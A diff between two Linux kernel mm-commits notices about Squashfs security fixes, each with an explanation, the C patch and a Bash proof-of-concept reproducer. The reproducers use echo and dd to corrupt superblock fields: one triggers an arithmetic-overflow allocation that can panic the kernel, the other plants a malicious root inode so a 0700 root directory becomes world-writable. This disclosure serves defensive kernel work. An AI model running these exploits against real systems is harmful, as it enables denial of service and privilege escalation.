@@ -1,49 +1,49 @@
 Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=100.103.45.18
 ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
-	t=1797313593;
-	b=SnK4v1mybA3qW7WAFXnQBE3bwejOg/Le61xNb9Nl8Y6nuWoeGRCZkGI5rYtAQqYAoGIP
-	 kYEQNkyY3v2aiJzTyvUuDiVl22mOUR3twQReTiCr1R8gUFk7vvofGjMwu/XzCrKwY2m7f
-	 86bJSzLwyxVeNfrv2QHdKf3xU+iEz7sRqYbv/LUhcq0g5WTKIAIIZ1/wJj9VKoEabj6ZS
-	 ApHQJIlOW2Cudnyhm69FNRLbzK/yum3nhh74mqYwNdKK5WuipRvDvu0w9ouqywL1fMMvU
-	 df30qDSEjUNxK4Pbw9cNeNoCuYS2v+ob2XmgdP+Hh3NfPuwuywCI7xsJtx+E1Wti2bQ==
+	t=1797313595;
+	b=hOJLyEWim04u83KQePX1P/mRqT8I7vItgSFqJ1Rj6hlMSuz73+tWwm/aNq8DTfbwIr+7
+	 wE5LprUWw+a8Q+0b42jhrDURJOz9J1UO3M3u4plORxpMCcmu10gMNhiSVoOEdOVfAf0h9
+	 PbMWVW1kXXuYHxtC7BelNi9mjc9ckDyaJlQmkgjc9rShpH5Gp0hYyvw/nrIx2OnbdDsRB
+	 yq+bUxwRirtCIyRJ1iIfiwJnwymwgYzIEVMyWd8J03MNzWeNVgGVb3Y0XjrQEBKsNIYos
+	 ESMmkhyWkx8nXBU3XfdfCjn+Z+zr3Lje2ngLFLY3cM82Cm5VwGFMs7RbxWQMIIMWPbg==
 ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1797313593;
+	a=rsa-sha256; c=relaxed/relaxed; t=1797313595;
 	h=Received:DKIM-Signature:Date:To:From:In-Reply-To:References:Subject:
 	 Message-Id;
-	bh=x/LMkRNoVw9hKPyQ7AIVVJ6u1zesOFsxZCMBfLRX+ng=;
-	b=UrO02PcHIWkAQv3l/DHUeXtlXKINSwKQ//7xYaWOH9qaw+o6kc7anKEErcGICR3x3FuV
-	 jY1vAU+GNQvl+BJOE2XIraMOWWhYsW69DhBRXeF7HxIZvFv4n6MbDiTGdE0VOfQbhRd9I
-	 pjK9VTKoYPiWCErAb4UrfjBt3jepydrf8OUL6dYzHUiCQ3yQPmgwE7JsyBo3FmK+Symuo
-	 793PHMjykz38aTCsCpRQml+mBVrpNhKEF29aoLqRaALME4mVz147BNBuIOZ489nZjS4DC
-	 Rl0ija7oea7aWRiG6YHQscAUxH731UkZRn5y0XvX+MiV03cm4/SK0E3n9bqOFMf1YmQ==
+	bh=dUiY0a3NGoYSygfT8t+DVHWuwMryYpD8CdNU84YZaO4=;
+	b=W5YGb9TzjZTCKgnJ8cXxqL/VZFxILFuKb50OW0pVlZdKtO09QMj6u8Dq12zdWS/yPsnv
+	 L7iuVmRQru9xtpSGbDDe9cj0CmucJC+tegKPX/ZCW+MLOYBme+LOKlrqAp5m/ldpvyI7m
+	 MD9cyTQCfujBgfdebvfjdSTz2zlUpdOjeSPqN7OlgZnZxuqiclA3Al/YS3CUX+y3u7d6s
+	 oTOfrVUTMQhfsFA2ENlQQweg0Lwn1w3y2/AQlmS0b5GfXx3zOBbYt3yHgWk6FIRnOs0D+
+	 rrkHT1CiKzHDaqOjwciObPYkefpo34SVSrnfLpGkYbK7yt1jixK6e1R534SRdoKXo1Q==
 ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
-	dkim=pass header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=QNaMQ+er;
+	dkim=pass header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=c0VErHub;
 	arc=none smtp.remote-ip=100.103.45.18
 Received: from smtp.kernel.org (quasi.space.kernel.org [100.103.45.18])
 	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
 	 key-exchange X25519 server-signature ECDSA (prime256v1))
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 6DE78606A31F
-	for <mm-commits@vger.kernel.org>; Tue, 15 Dec 2026 05:46:33 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 6B647606A31D
+	for <mm-commits@vger.kernel.org>; Tue, 15 Dec 2026 05:46:35 +0000 (UTC)
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (1024-bit key) header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=QNaMQ+er
-Received: by smtp.kernel.org (Postfix) with ESMTPSA id 388541F00936;
-	Tue, 15 Dec 2026 05:46:33 +0000 (UTC)
+	dkim=pass (1024-bit key) header.d=linux-foundation.org header.i=@linux-foundation.org header.a=rsa-sha256 header.s=korg header.b=c0VErHub
+Received: by smtp.kernel.org (Postfix) with ESMTPSA id E84491F00936;
+	Tue, 15 Dec 2026 05:46:34 +0000 (UTC)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-	d=linux-foundation.org; s=korg; t=1797313593;
-	bh=x/LMkRNoVw9hKPyQ7AIVVJ6u1zesOFsxZCMBfLRX+ng=;
+	d=linux-foundation.org; s=korg; t=1797313595;
+	bh=dUiY0a3NGoYSygfT8t+DVHWuwMryYpD8CdNU84YZaO4=;
 	h=Date:To:From:In-Reply-To:References:Subject;
-	b=QNaMQ+erMxnhmBKeLG5voequovYZwjhbOEgQBDgHHHzwk8CdVwjAOq8ev7qqg32L6
-	 IUY/UJPv/oolY61/G58BzKkpT4CRtH+kj5KcO92wRujfVQlWj9J1XKvktABYMYKcrB
-	 2lXslC3yuroxORR4Jrp/oiFNmAF7uaB/Lmir0elg=
-Date: Mon, 14 Dec 2026 21:46:32 -0800
+	b=c0VErHubAduxhYXZLHEpAo9EZWof1hcJWqvQfljloSF7DGwMp9E8y8qvgCwj/nE3b
+	 /rWzgHMQoRud119B6Jo682vKn+hE2qlXgdjsidftYMdAdULWy0hXi7JwT4oH7EACQm
+	 btV6kOD9HYt9SfzWp50XNquqbqTDqH7JSXgFASvc=
+Date: Mon, 14 Dec 2026 21:46:34 -0800
 To: mm-commits@vger.kernel.org,phillip@squashfs.org.uk,
 	akpm@linux-foundation.org
 From: Andrew Morton <akpm@linux-foundation.org>
-In-Reply-To: <20261209235049.821595-12-phillip@squashfs.org.uk>
-References: <20261209235049.821595-12-phillip@squashfs.org.uk>
-Subject: [merged mm-nonmm-stable] squashfs-fix-fragment-index-table-length-too-large-exploit.patch removed from -mm tree
-Message-Id: <20261215054633.388541F00936@smtp.kernel.org>
+In-Reply-To: <20261209235049.821595-13-phillip@squashfs.org.uk>
+References: <20261209235049.821595-13-phillip@squashfs.org.uk>
+Subject: [merged mm-nonmm-stable] squashfs-sanity-check-inode-metadata-block-location.patch removed from -mm tree
+Message-Id: <20261215054634.E84491F00936@smtp.kernel.org>
 X-Mailing-List: mm-commits@vger.kernel.org
 List-Id: <mm-commits.vger.kernel.org>
 List-Post: <mailto:mm-commits@vger.kernel.org>
@@ -55,71 +55,69 @@ Precedence: list
 
 
 The quilt patch titled
-     Subject: Squashfs: fix fragment index table length too large exploit
+     Subject: Squashfs: sanity check inode metadata block location
 has been removed from the -mm tree.  Its filename was
-     squashfs-fix-fragment-index-table-length-too-large-exploit.patch
+     squashfs-sanity-check-inode-metadata-block-location.patch
 
 This patch was dropped because it was merged into the mm-nonmm-stable branch
 of git://git.kernel.org/pub/scm/linux/kernel/git/akpm/mm
 
 ------------------------------------------------------
 From: Phillip Lougher <phillip@squashfs.org.uk>
-Subject: Squashfs: fix fragment index table length too large exploit
-Date: Wed, 09 Dec 2026 23:50:37 +0000
+Subject: Squashfs: sanity check inode metadata block location
+Date: Wed, 09 Dec 2026 23:50:38 +0000
 
-An attacker can manipulate the fragment count and the fragment table
-start values in the superblock, and force the code to kmalloc()
-a 4 Mbyte memory region, or try to allocate larger values which
-will fail with a warning, and which will panic the kernel if panic on
-warn is set.
+An inode reference in Squashfs is represented as a tuple, the location
+of the compressed metadata block the inode is in, and the offset into
+the uncompressed block.  The location is not absolute and it is instead
+encoded as an offset from the start of the inode table.
 
-If the allocation succeeds, these invalid values will be caught when the
-code tries to read the data from disk, but, this leaves a small time
-window where the 4 Mbyte block is allocated before being freed when
-the mount of the filesystem fails.
+An attacker could manipulate the inode reference to make it point to a
+replacement malicious inode stored elsewhere, outside the inode table.
+This is because the code does not check that the location is valid and
+is within the inode table.
 
-The exploit relies on arithmetic overflow to evade the following sanity
-check:
+In practice this exploit is hard to achieve because metadata in Squashfs
+is compressed by default, and so the compressed metadata cannot be
+directly altered.  In addition due to sanity checking at mount time
+there are no gaps in the filesystem to hide a malicious inode.
 
-	if (fragment_table_start + length > next_table)
+Also anyone with access to Mksquahfs/Unsquashfs can copy and recreate
+the filesystem incorporating whatever changes they want.
 
-Specifically, the values of fragment_table_start and length can be
-chosen so that they overflow an unsigned long long, and so appear less
-than next_table.
+However there are a number of exploit scenarios here.  Many embedded
+systems or secure systems have deliberately restricted installations
+with only basic tools, and lack any Mksquashfs/Unsquashfs.  But exploits
+due to this bug can be achieved with only echo and dd.
 
-Typically, the maximum memory that can be allocated with kmalloc() is
-4 Mbytes.  So if length is 4 Mbytes, this means fragment_table_start
-needs to be 2^64 - 4 Mbytes, to achieve overflow and produce a zero
-length.
+An example exploit is where a Squashfs filesystem root directory has
+permissions 0700 (u=rxw), where only the superuser can enter the
+directory and access the content within. But using this bug an attacker
+could place a malicious root inode in the inode lookup table (used by
+NFS) which has the permissions changed to 0777 (a=rwx), and then update
+the root_inode field in the superblock to point to that.  On
+reboot/remount this will make the directory accesisible to unprivileged
+users.
 
-This value is beyond the end of any block device, because the maximum
-block device is 2^63 - 512 in size (LLONG_MAX >> 9 sectors of 512
-bytes).
+The following shell script acts as a reproducer and proof of concept.
 
-In practice this means such a large value will be caught when the code
-immediately after allocation tries to read the data off disk:
-
- 	table = squashfs_read_table(sb, fragment_table_start, length);
-
-However, the code should check for validity before allocating a large
-kmalloc() area, because such allocations can cause memory pressure or
-cause the kernel to panic.
-
-This commit checks that fragment_table_start is not too large, and
-ensures arithmetic overflow does not occur.
+This commit blocks such attempts by adding a new helper
+squashfs_inode_start() which adds additional sanity checking, first
+ensuring no arithmetic operations overflow, and second checking that
+the inode is within the inode table.
 
 Reproducer
-=========
+==========
 
-The following script if the eploit works, will fail with the mount
-error
+The following Bash script uses echo and dd to achieve the previously
+discussed exploit.  If the exploit is successful the root directory
+permisions will be changed to 0777 (a=rwx), but otherwise the filesystem
+is unchanged.
 
-mount: attempt to access beyond end of device
-
-=================================================================
+======================================================================
 #!/bin/bash
 
-ARGS="-quiet -no-progress"
+ARGS="-no-sparse -no-hardlinks -no-progress -quiet -inode-time 0 -mkfs-time 0"
 
 finish() {
 	popd 2>&1 > /dev/null
@@ -127,86 +125,160 @@ finish() {
 	exit 1
 }
 
-# Create a Squashfs filesystem with a single file.
-#
 DIR=$(mktemp -d)
 
 pushd $DIR 2>&1 > /dev/null
 
-echo Create the Squashfs filesystem
+# Create a Squashfs pseudo file which is fed to Mksquashfs
+echo Create a Squashfs pseudo file which is fed to Mksquashfs
 
-if ! mksquashfs - img.sqsh -p "/ d 0777 0 0" -p "/file f 0777 0 0 echo hello" $ARGS; then
+dd if=/dev/zero of=zero bs=1024 count=1 status=none
+for i in $(seq 1 100); do
+	echo "$i l zero" >> pseudo
+done
+
+# Create a Squashfs filesystem with the root directory permissions u=rwx (0700)
+echo "Create a Squashfs filesystem with the root directory permissions u=rwx (0700)"
+
+if ! mksquashfs - img.sqsh -pf pseudo -p "/ d 0700 0 0" $ARGS; then
 	echo Failed to create Squashfs filesystem
 	finish
-
 fi
 
-# The fragments field (fragment count) in the superblock is at offset
-# 16 bytes.
+# The root_inode field in the superblock points to the compressed metadata
+# block and offset within it, where the root inode is stored.
 #
-# Over-write the fragments count with 268,435,456 little-endian.
-# This will make the kernel try to kmalloc() 4 Mbytes to hold the
-# fragment index table.
+# Create a malicious root inode and hide it in the inode lookup table.
+# Because of mount time checking, there are no gaps between metadata tables
+# where it can be hidden, and it can't be hidden after the file system end,
+# because this is checked.
+
+# Write malicious inode, this is the same as the original root inode, except
+# it is uncompressed, and the permissions are set to 0777.
+/usr/bin/echo -en "\x20\x80\x01\x00\xff\x01\x00\x00\x00\x00\x00\x00\x00\x00\
+\x65\x00\x00\x00\x00\x00\x00\x00\x02\x00\x00\x00\xec\x03\x00\x00\x00\x00\x00\
+\x00" > file
+
+# Place new root inode inside the inode lookup table
+echo Place new root inode inside the inode lookup table
+
+dd bs=1 seek=960 if=file of=img.sqsh count=34 conv=notrunc status=none
+
+# Update the root_inode field in the superblock to point to our new inode
+# The start block is an offset from the inode_table_start, and not an
+# absolute value.  The start of the inode table is 113, the new inode
+# is placed at position 964, and so the offset is 851. Because we've only
+# stored one inode in the metadata block, the offset into that block is 0.
 #
+echo Update the root_inode field in the superblock to point to our new inode
 
-# Write 268,435,456 in little-endian format to file
-/usr/bin/echo -en "\x00\x00\x00\x10" > file
+/usr/bin/echo -en "\x00\x00\x4f\x03" > file
 
-# Over-write the fragments count in the superblock
-echo Over-write the fragments count in the superblock
-
-dd bs=1 seek=16 if=file of=img.sqsh count=4 conv=notrunc status=none
-
-# The fragment table start (start of the index table) in the superblock
-# is at offset 80 bytes.
-#
-# Over-write the value with 2^64 - 4 Mbytes little-endian.
-# This value with the index table length will overflow an unsigned
-# long long, giving the value 0.  This will evade the sanity check.
-
-# Write 2^64 - 4 Mbytes in little-endian format to file
-/usr/bin/echo -en "\x00\x00\xc0\xff\xff\xff\xff\xff" > file
-
-# Over-write the fragment table start in the superblock
-echo Over-write the fragment table start in the superblock
-
-dd bs=1 seek=80 if=file of=img.sqsh count=8 conv=notrunc status=none
+dd bs=1 seek=32 if=file of=img.sqsh count=4 conv=notrunc status=none
 
 # Mount the filesystem to /mnt
 echo Mount the filesystem to /mnt
-
-# If the eploit works, the mount will fail with
-# mount: attempt to access beyond end of device
 
 if ! mount -t squashfs img.sqsh /mnt; then
 	echo Mount of Squashfs filesystem failed
 	finish
 fi
 
-popd 2>&1 > /dev/null
+# Stat /mnt, if the exploit is successful, permissions should be 0777
+echo Stat /mnt, if the exploit is successful, permissions should be 0777
+
+stat /mnt
+
+popd 2>&1> /dev/null
 
 rm -rf $DIR
-=================================================================
+======================================================================
 
-Link: https://patch.msgid.link/20261209235049.821595-12-phillip@squashfs.org.uk
+Link: https://patch.msgid.link/20261209235049.821595-13-phillip@squashfs.org.uk
 Signed-off-by: Phillip Lougher <phillip@squashfs.org.uk>
 Signed-off-by: Andrew Morton <akpm@linux-foundation.org>
 
- fs/squashfs/fragment.c |    3 ++-
- 1 file changed, 2 insertions(+), 1 deletion(-)
+ fs/squashfs/inode.c            |   17 ++++++++++-------
+ fs/squashfs/squashfs_helpers.h |   18 ++++++++++++++++++
+ 2 files changed, 28 insertions(+), 7 deletions(-)
 
---- a/fs/squashfs/fragment.c~squashfs-fix-fragment-index-table-length-too-large-exploit
-+++ a/fs/squashfs/fragment.c
-@@ -72,7 +72,8 @@ __le64 *squashfs_read_fragment_index_tab
- 	 * this check also traps instances where fragment_table_start is
- 	 * incorrectly larger than the next table start
- 	 */
--	if (fragment_table_start + length > next_table)
-+	if (fragment_table_start >= next_table ||
-+				length > (next_table - fragment_table_start))
- 		return ERR_PTR(-EINVAL);
+--- a/fs/squashfs/inode.c~squashfs-sanity-check-inode-metadata-block-location
++++ a/fs/squashfs/inode.c
+@@ -109,8 +109,8 @@ int squashfs_read_inode(struct inode *in
+ {
+ 	struct super_block *sb = inode->i_sb;
+ 	struct squashfs_sb_info *msblk = sb->s_fs_info;
+-	u64 block = squashfs_inode_blk(ino) + msblk->inode_table;
+-	int offset = squashfs_inode_offset(ino);
++	s64 block = squashfs_inode_start(msblk, ino), sblock = block;
++	int offset = squashfs_inode_offset(ino), soffset = offset;
+ 	int err, type;
+ 	union squashfs_inode squashfs_ino;
+ 	struct squashfs_base_inode *sqshb_ino = &squashfs_ino.base;
+@@ -118,11 +118,14 @@ int squashfs_read_inode(struct inode *in
  
- 	table = squashfs_read_table(sb, fragment_table_start, length);
+ 	TRACE("Entered squashfs_read_inode\n");
+ 
++	if (block < 0)
++		goto bad_block_val;
++
+ 	/*
+ 	 * Read inode base common to all inode types.
+ 	 */
+-	err = squashfs_read_metadata(sb, sqshb_ino, &block,
+-				&offset, sizeof(*sqshb_ino));
++	err = squashfs_read_metadata(sb, sqshb_ino, &sblock,
++				&soffset, sizeof(*sqshb_ino));
+ 	if (err < 0)
+ 		goto failed_read;
+ 
+@@ -130,9 +133,6 @@ int squashfs_read_inode(struct inode *in
+ 	if (err)
+ 		goto failed_read;
+ 
+-	block = squashfs_inode_blk(ino) + msblk->inode_table;
+-	offset = squashfs_inode_offset(ino);
+-
+ 	type = le16_to_cpu(sqshb_ino->inode_type);
+ 	switch (type) {
+ 	case SQUASHFS_REG_TYPE: {
+@@ -464,6 +464,9 @@ int squashfs_read_inode(struct inode *in
+ 
+ 	return 0;
+ 
++bad_block_val:
++	err = block;
++
+ failed_read:
+ 	ERROR("Unable to read inode 0x%llx\n", ino);
+ 	return err;
+--- a/fs/squashfs/squashfs_helpers.h~squashfs-sanity-check-inode-metadata-block-location
++++ a/fs/squashfs/squashfs_helpers.h
+@@ -47,6 +47,24 @@ static inline u16 squashfs_inode_offset(
+ 	return inode & 0xffff;
+ }
+ 
++static inline s64 squashfs_inode_start(struct squashfs_sb_info *msblk, s64 inode)
++{
++	s64 start;
++
++	if (inode < 0)
++		return -EINVAL;
++
++	if (S64_MAX - msblk->inode_table < squashfs_inode_blk(inode))
++		return -EINVAL;
++
++	start = msblk->inode_table + squashfs_inode_blk(inode);
++
++	if (start >= msblk->directory_table)
++		return -EINVAL;
++
++	return start;
++}
++
+ static inline s64 squashfs_mkinode(u32 start, u16 offset)
+ {
+ 	return ((s64)start << 16) | offset;
 _
 
 Patches currently in -mm which might be from phillip@squashfs.org.uk are
